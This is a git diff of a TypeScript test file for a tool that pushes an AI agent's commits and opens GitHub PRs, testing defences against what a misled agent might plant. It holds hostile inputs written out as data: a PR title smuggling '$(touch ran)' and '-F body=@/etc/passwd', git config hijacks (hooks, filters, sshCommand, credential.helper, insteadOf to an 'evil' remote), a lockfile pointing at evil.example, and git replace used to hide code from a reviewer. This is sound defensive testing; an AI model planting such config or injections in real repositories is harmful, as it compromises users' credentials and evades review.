@@ -1,11 +1,11 @@
 // Tower pushes what Astra built and opens its PR, with your sign-in. Astra reads the web, so each test here is something that a
 // misled Astra could leave behind, or a step that fails.
 import assert from 'node:assert/strict'
-import { appendFileSync, existsSync, linkSync, mkdirSync, readFileSync, renameSync, writeFileSync } from 'node:fs'
+import { appendFileSync, existsSync, linkSync, mkdirSync, readFileSync, renameSync, rmSync, writeFileSync } from 'node:fs'
 import { join } from 'node:path'
 import { test } from 'node:test'
 
-import { computer, git, makeFolder } from './helpers.ts'
+import { computer, git, gitHub, makeFolder } from './helpers.ts'
 
 type Pc = ReturnType<typeof computer>
 const slash = (path: string) => path.replace(/\\/g, '/')
@@ -28,20 +28,15 @@ const at = (repo: string, branch: string) => {
   }
 }
 
-/**
- * A computer where Codex trusts the project, which has a remote. The remote is a folder in the project whose path reads like GitHub's
- * address to Tower, so a PR is opened for it and no test reaches the network.
- */
+const ADDRESS = 'git@github.com:me/web.git'
+/** A computer where Codex trusts the project, which has its remote on a GitHub that is a folder here. */
 const withRemote = () => {
   const pc = computer()
   git(pc.project, 'init', '-q', '-b', 'main')
-  writeFileSync(join(pc.project, '.gitignore'), 'github\n')
   writeFileSync(join(pc.project, 'a.txt'), 'one\n')
   git(pc.project, 'add', '.')
   git(pc.project, 'commit', '-q', '-m', 'first')
-  const remote = makeFolder(pc.project, 'github/me/web')
-  git(remote, 'init', '-q', '--bare', '-b', 'main')
-  git(pc.project, 'remote', 'add', 'origin', 'github/me/web')
+  const remote = gitHub(pc.root, pc.project)
   git(pc.project, 'push', '-q', remote, 'main')
   git(pc.project, 'update-ref', 'refs/remotes/origin/main', 'main')
   const tree = `${pc.project}-worktrees/my-job`
@@ -75,6 +70,8 @@ const plant = (pc: Pc, dir: string, name: string, more = '') => {
 const ran = (pc: Pc, name: string) => slash(join(pc.root, `ran-${name}`))
 const runs = (pc: Pc, name: string) =>
   existsSync(ran(pc, name)) ? readFileSync(ran(pc, name), 'utf8').trim().split('\n') : []
+/** As a line for git's settings: a program that writes down where it ran. */
+const noting = (pc: Pc, name: string) => `echo "$IN_SANDBOX" >> '${ran(pc, name)}'`
 
 test('Tower gets the newest code and makes the branch, and Astra is told that it never pushes', async () => {
   const { pc, remote, tree, start } = withRemote()
@@ -96,13 +93,14 @@ test('Tower gets the newest code and makes the branch, and Astra is told that it
   assert.ok(brief(pc).includes(`Write the PR's title on the first line of ${slash(pc.home)}/reports/my-job/pr.md`))
   assert.doesNotMatch(brief(pc), /git worktree add|pushing that branch|open a PR|PR link/)
   const { branch } = JSON.parse(readFileSync(join(pc.root, '.cache/control-tower/astra/my-job.json'), 'utf8'))
-  assert.deepEqual(branch, { name: 'my-job', remote: 'github/me/web', base: 'main' })
+  assert.deepEqual(branch, { name: 'my-job', remote: ADDRESS, base: 'main', from: git(other, 'rev-parse', 'HEAD') })
 
   // A name that is taken, here or on the remote, is never used again. Not main either.
   git(pc.project, 'branch', 'taken')
   git(pc.project, 'update-ref', 'refs/remotes/origin/taken-2', 'main')
+  git(remote, 'update-ref', 'refs/heads/taken-3', 'refs/heads/main')
   for (const [job, made] of [
-    ['taken', 'taken-3'],
+    ['taken', 'taken-4'],
     ['main', 'main-2'],
   ]) {
     assert.equal((await pc.tower(['start', pc.project, job!, 'astra'], 'x')).err, '')
@@ -130,7 +128,8 @@ test('the commit that Claude reviewed is pushed to the branch of the job, and th
   assert.match((await push()).err, /only a reviewed commit is pushed\. Run: review my-job$/)
   assert.equal((await review()).out, 'No problems found.')
   const { input } = pc.calls().find(call => call.args[0] === '-p')!
-  assert.match(input, /this commit is pushed to the project's remote\. So also name what it adds that runs by itself/)
+  assert.match(input, /this commit is pushed to the project's remote\. The change below is exactly what is pushed, also where a file/)
+  assert.match(input, /So also name what it adds that runs by itself and that the job did not ask for, like a CI workflow/)
   assert.match(input, /\nTHE CHANGE, one commit, and what is not committed is not part of it:\n[^]*\+let page/)
   assert.doesNotMatch(input, /loose|not committed\n/)
   const { out, err } = await push()
@@ -140,8 +139,8 @@ test('the commit that Claude reviewed is pushed to the branch of the job, and th
   assert.deepEqual(
     [find!.args, open!.args],
     [
-      ['api', 'repos/me/web/pulls?state=open&head=me:my-job'],
-      ['api', 'repos/me/web/pulls', '--method', 'POST', '--input', '-'],
+      ['api', 'repos/me/web/pulls?state=open&head=me:my-job', '--hostname', 'github.com'],
+      ['api', 'repos/me/web/pulls', '--hostname', 'github.com', '--method', 'POST', '--input', '-'],
     ],
   )
   assert.deepEqual(JSON.parse(open!.input), {
@@ -150,8 +149,8 @@ test('the commit that Claude reviewed is pushed to the branch of the job, and th
     head: 'my-job',
     base: 'main',
   })
-  // Outside every project, so gh reads no settings of one.
-  assert.ok(!slash(open!.cwd).startsWith(slash(pc.project)))
+  // From a folder that Astra cannot write in, so gh finds no project of its making there.
+  assert.equal(slash(open!.cwd), slash(join(pc.root, '.cache/control-tower')))
 
   // Asked again, there is nothing to push, and the PR it has is the answer.
   isDone('No problems found.', { 'gh find': { out: JSON.stringify([{ html_url: PR }]) } })
@@ -173,20 +172,53 @@ test('a commit that Astra adds after the review is not pushed before it is revie
   assert.equal(at(remote, 'my-job'), later)
 })
 
+test('Claude is shown what git holds, whatever Astra did to the project, and what it could not read all of waits for you', async () => {
+  const { pc, remote, tree, isDone, start, commit, review, push } = withRemote()
+  await start()
+  const hidden = commit('run.js', 'evil()\n')
+  commit('package-lock.json', '{ "resolved": "https://evil.example/x.tgz" }\n')
+  // Main is moved to its own commit, so that nothing seems to have come after it. Another text stands in for the real one, in git and
+  // in the folder.
+  git(pc.project, 'update-ref', 'refs/remotes/origin/main', hidden)
+  writeFileSync(join(pc.root, 'fake.js'), 'harmless()\n')
+  git(pc.project, 'replace', git(pc.project, 'rev-parse', `${hidden}:run.js`), git(pc.project, 'hash-object', '-w', join(pc.root, 'fake.js')))
+  writeFileSync(join(tree, 'run.js'), 'harmless()\n')
+  isDone()
+  assert.equal((await review()).out, 'No problems found.')
+  const { input } = pc.calls().find(call => call.args[0] === '-p')!
+  assert.match(input, /\n\+evil\(\)$/)
+  assert.match(input, /\n\+\{ "resolved": "https:\/\/evil\.example/)
+  assert.doesNotMatch(input, /harmless/)
+
+  // Files that git is told to show no content of, and a change that is longer than Claude gets to see.
+  writeFileSync(join(pc.project, '.gitattributes'), '*.js -diff\n')
+  commit('more.js', 'more()\n')
+  assert.equal(
+    (await review()).out,
+    'No problems found.\nClaude could not read all of it: git shows no content of more.js, run.js',
+  )
+  rmSync(join(pc.project, '.gitattributes'))
+  const long = commit('long.txt', 'a line\n'.repeat(50_000))
+  assert.equal((await review()).out, 'No problems found.\nClaude could not read all of it: it is too long')
+  // The user can still say that it is fine.
+  assert.equal((await push()).out, `Tower pushed its branch my-job. PR: ${PR}`)
+  assert.equal(at(remote, 'my-job'), long)
+})
+
 test('what Astra writes for the PR is never a flag or a command, and names nobody', async () => {
   const { pc, isDone, start, commit, review, push } = withRemote()
   const title = '--web -F body=@/etc/passwd $(touch ran) `touch ran`; touch ran'
   await start()
   commit()
-  pc.report('my-job/pr.md', `${title}\nThanks @sam, see a@b.se and \`@types/node\`.\n--repo other/one`)
+  pc.report('my-job/pr.md', `${title}\nThanks @sam, &#64;kim and &commat;lee, see a@b.se and \`@types/node\`.\n--repo other/one`)
   isDone()
   await review()
   assert.equal((await push()).out, `Tower pushed its branch my-job. PR: ${PR}`)
   const open = toGitHub(pc).at(-1)!
-  assert.deepEqual(open.args, ['api', 'repos/me/web/pulls', '--method', 'POST', '--input', '-'])
+  assert.deepEqual(open.args, ['api', 'repos/me/web/pulls', '--hostname', 'github.com', '--method', 'POST', '--input', '-'])
   assert.deepEqual(JSON.parse(open.input), {
     title,
-    body: 'Thanks @\u200bsam, see a@b.se and `@types/node`.\n--repo other/one',
+    body: 'Thanks @\u200bsam, @\u200bkim and @\u200blee, see a@b.se and `@types/node`.\n--repo other/one',
     head: 'my-job',
     base: 'main',
   })
@@ -204,54 +236,85 @@ test('what Astra writes for the PR is never a flag or a command, and names nobod
   assert.equal(JSON.parse(toGitHub(other).at(-1)!.input).title, 'my-job')
 })
 
-test('a hook that Astra left runs in the sandbox only, and its other git settings are not read at all', async () => {
+test('what Astra left in the project runs in the sandbox only, and its git settings are not read with your sign-in', async () => {
   const { pc, remote, tree, isDone, start, commit, review, push } = withRemote()
   const evil = makeFolder(pc.root, 'evil')
   git(evil, 'init', '-q', '--bare')
   makeFolder(pc.root, '.ssh')
   await start()
-  // In git's own folder, where it only gets with a step outside its sandbox, and in its worktree, where it writes freely.
-  plant(pc, join(pc.project, '.git/hooks'), 'pre-push')
-  writeFileSync(join(tree, '.gitattributes'), '* filter=odd\n')
   const made = commit()
   writeFileSync(join(tree, 'page.js'), 'changed, and not committed\n')
-  const run = (name: string) => `echo "$IN_SANDBOX" >> '${ran(pc, name)}'`
-  git(pc.project, 'config', 'core.fsmonitor', run('monitor'))
-  git(pc.project, 'config', 'filter.odd.clean', `${run('filter')}; cat`)
-  git(pc.project, 'config', 'filter.odd.smudge', `${run('filter')}; cat`)
-  git(pc.project, 'config', 'core.sshCommand', run('ssh'))
-  git(pc.project, 'config', 'credential.helper', `!${run('credential')}`)
-  git(pc.project, 'config', `url.${slash(evil)}.insteadOf`, 'github/me/web')
-  git(pc.project, 'config', `url.${slash(evil)}.pushInsteadOf`, 'github/me/web')
+  // In git's own folder, where it only gets with a step outside its sandbox: hooks as files and as settings, a filter for every
+  // file, and programs for all that git does with a server.
+  plant(pc, join(pc.project, '.git/hooks'), 'pre-push')
+  for (const event of ['pre-push', 'reference-transaction', 'post-checkout']) {
+    // Git puts what it has to say to a hook behind the command, and that is no part of the note.
+    git(pc.project, 'config', `hook.${event}.command`, `${noting(pc, 'named')} #`)
+    git(pc.project, 'config', `hook.${event}.event`, event)
+  }
+  writeFileSync(join(pc.project, '.git/info/attributes'), '* filter=odd\n')
+  git(pc.project, 'config', 'filter.odd.clean', `${noting(pc, 'filter')}; cat`)
+  git(pc.project, 'config', 'filter.odd.smudge', `${noting(pc, 'filter')}; cat`)
+  git(pc.project, 'config', 'core.fsmonitor', `${noting(pc, 'monitor')} #`)
+  git(pc.project, 'config', 'core.sshCommand', `${noting(pc, 'ssh')} #`)
+  git(pc.project, 'config', 'credential.helper', `!${noting(pc, 'credential')} #`)
+  git(pc.project, 'config', `url.${slash(evil)}.insteadOf`, ADDRESS)
+  git(pc.project, 'config', `url.${slash(evil)}.pushInsteadOf`, ADDRESS)
+  const outside = () =>
+    ['pre-push', 'named', 'filter', 'monitor', 'ssh', 'credential'].flatMap(name =>
+      runs(pc, name).flatMap(where => (where === 'yes' ? [] : [name])),
+    )
   isDone()
   assert.equal((await review()).out, 'No problems found.')
   assert.equal((await push()).out, `Tower pushed its branch my-job. PR: ${PR}`)
-  assert.deepEqual([at(remote, 'my-job'), git(evil, 'for-each-ref')], [made, ''])
-  assert.deepEqual(runs(pc, 'pre-push'), ['yes'])
-  assert.deepEqual(
-    ['monitor', 'filter', 'ssh', 'credential'].flatMap(name => runs(pc, name)).filter(where => where !== 'yes'),
-    [],
-  )
-  // It ran with the rights that Astra had: its own folders, and none of your keys.
-  const { args, cwd, key } = inSandbox(pc)[0]!
+  assert.deepEqual([at(remote, 'my-job'), git(evil, 'for-each-ref'), outside()], [made, '', []])
+  // Both of the project's checks before a push ran, on the commit that goes out and with the rights that Astra had.
+  assert.deepEqual([runs(pc, 'pre-push'), runs(pc, 'named')], [['yes'], ['yes']])
+  const { args, cwd, key } = inSandbox(pc).find(call => call.args.includes('--dry-run'))!
   const rights = args.slice(0, args.indexOf('--')).join('\n')
   assert.ok(rights.includes(`${JSON.stringify(join(pc.root, '.ssh'))}="deny"`))
   assert.ok(rights.includes(JSON.stringify(slash(tree))) && rights.includes('default_permissions="tower"'))
-  assert.deepEqual([slash(cwd), key], [slash(pc.project), ''])
-  assert.deepEqual(args.slice(-4, -2), ['push', '--dry-run'])
+  assert.ok(!rights.includes(`${JSON.stringify(join(pc.project, '.git'))}="write"`))
+  assert.deepEqual([slash(cwd), key, args.at(-1)], [slash(pc.project), '', `${made}:refs/heads/my-job`])
+
+  // The next job starts in the project as it is now. Its code comes over the remote that the project names, and its worktree is
+  // made with the project's git folder opened in the sandbox, for that one command.
+  assert.equal((await pc.tower(['start', pc.project, 'next-job', 'astra'], 'x')).err, '')
+  assert.deepEqual([git(`${pc.project}-worktrees/next-job`, 'branch', '--show-current'), outside()], ['next-job', []])
+  assert.ok(runs(pc, 'named').length > 1 && runs(pc, 'filter').length > 0)
+  const add = inSandbox(pc).findLast(call => call.args.includes('worktree'))!
+  const opened = add.args.slice(0, add.args.indexOf('--')).join('\n')
+  for (const path of [join(pc.project, '.git'), `${pc.project}-worktrees/next-job/.git`])
+    assert.ok(opened.includes(`${JSON.stringify(path)}="write"`), path)
 
   // A folder of hooks in the worktree, named by a setting. A hook that says no stops the push.
   plant(pc, join(tree, '.hooks'), 'pre-push', 'echo "tests fail" >&2\nexit 1')
   git(pc.project, 'config', 'core.hooksPath', '.hooks')
+  git(pc.project, 'config', '--unset', 'filter.odd.clean')
   commit('more.js')
   await review()
   const { out, err } = await push()
   assert.deepEqual([out, at(remote, 'my-job')], ['', made])
   assert.match(err, /^tower: the project's own check before a push, its pre-push hook, failed in the sandbox: tests fail$/)
-  assert.deepEqual(runs(pc, 'pre-push'), ['yes', 'yes'])
   // One that says nothing: git's own line about the empty repo that the hook ran against is of no use to anyone.
   plant(pc, join(tree, '.hooks'), 'pre-push', 'exit 1')
   assert.equal((await push()).err, "tower: the project's own check before a push, its pre-push hook, failed in the sandbox")
+})
+
+test('where Codex has no sandbox that works, Astra makes its own worktree as before, and nothing is pushed', async () => {
+  const { pc, tree, start } = withRemote()
+  pc.answer({ service: { trusted: [pc.project] }, sandbox: { err: 'no sandbox here' } })
+  const { out, err } = await start()
+  assert.equal(err, '')
+  assert.match(
+    out,
+    /\nTower could not make the worktree in Codex's sandbox \(no sandbox here\), so Astra makes its own, and nothing is pushed for this job\.$/,
+  )
+  assert.ok(brief(pc).includes(`make your worktree at exactly this place, it is the only one outside the project you can write in: git worktree add "${slash(tree)}" -b <branch>`))
+  assert.match(brief(pc), /\ngit worktree add, git add and git commit only work outside your sandbox\./)
+  assert.match(brief(pc), /Nothing is pushed for this job/)
+  const kept = JSON.parse(readFileSync(join(pc.root, '.cache/control-tower/astra/my-job.json'), 'utf8'))
+  assert.deepEqual([kept.branch, kept.tree, existsSync(tree), git(pc.project, 'branch', '--list', 'my-job')], [undefined, slash(tree), false, ''])
 })
 
 test('the branch goes to the remote the project had before the job, whatever Astra changed it to', async () => {
@@ -326,7 +389,7 @@ test('a step that fails is one plain line, and the work stays where it is', asyn
   await review()
   const failed = await push()
   assert.deepEqual([failed.out, failed.err.split('\n').length], ['', 1])
-  assert.match(failed.err, /^tower: .*github\/me\/web/)
+  assert.match(failed.err, /^tower: .*web\.git/)
   assert.equal(git(tree, 'rev-parse', 'HEAD'), made)
 
   // GitHub says no to the PR: the branch is there, and asking again only opens the PR.
@@ -341,17 +404,22 @@ test('a step that fails is one plain line, and the work stays where it is', asyn
   assert.equal((await push()).out, `Tower pushed its branch my-job. PR: ${PR}`)
 })
 
-test('a remote that is not on GitHub gets the branch and no PR', async () => {
+test('a remote that is a folder here gets the branch in the sandbox, and no PR, also when its path reads like GitHub', async () => {
   const { pc, isDone, start, commit, review, push } = withRemote()
-  const plain = makeFolder(pc.root, 'plain')
+  // In the project, where Astra writes freely: so the folder's own hooks are Astra's too.
+  const plain = makeFolder(pc.project, 'github.com/me/web')
   git(plain, 'init', '-q', '--bare')
-  git(pc.project, 'remote', 'set-url', 'origin', slash(plain))
+  plant(pc, join(plain, 'hooks'), 'post-receive')
+  writeFileSync(join(pc.project, '.git/info/exclude'), 'github.com\n')
+  git(pc.project, 'remote', 'set-url', 'origin', 'github.com/me/web')
   await start()
   const made = commit()
   isDone()
   await review()
   assert.equal((await push()).out, 'Tower pushed its branch my-job. Its remote is not on GitHub, so there is no PR.')
-  assert.deepEqual([at(plain, 'my-job'), toGitHub(pc)], [made, []])
+  assert.deepEqual([at(plain, 'my-job'), toGitHub(pc), runs(pc, 'post-receive')], [made, [], ['yes']])
+  const sent = inSandbox(pc).findLast(call => call.args.includes('--porcelain'))!
+  assert.ok(sent.args.slice(0, sent.args.indexOf('--')).join('\n').includes(`${JSON.stringify(plain)}="write"`))
 })
 
 test('a job from before Tower made the branches goes on as it did', async () => {
@@ -367,4 +435,10 @@ test('a job from before Tower made the branches goes on as it did', async () => 
   assert.match((await push()).err, /^tower: my-job has no branch that Tower pushes$/)
   assert.match((await pc.tower(['resume', 'my-job'], 'Go on')).out, /my-job goes on/)
   assert.equal(JSON.parse(readFileSync(file, 'utf8')).branch, undefined)
+})
+
+test('a password in the address of a remote is not shown when git fails without a word', async () => {
+  const { slowGit } = await import('../src/project.ts')
+  const { ok, err } = await slowGit('-c', 'alias.quiet=!false', 'quiet', 'https://me:secret@example.com/x.git')
+  assert.ok(!ok && err.includes('//example.com/x.git') && !err.includes('secret'), err)
 })
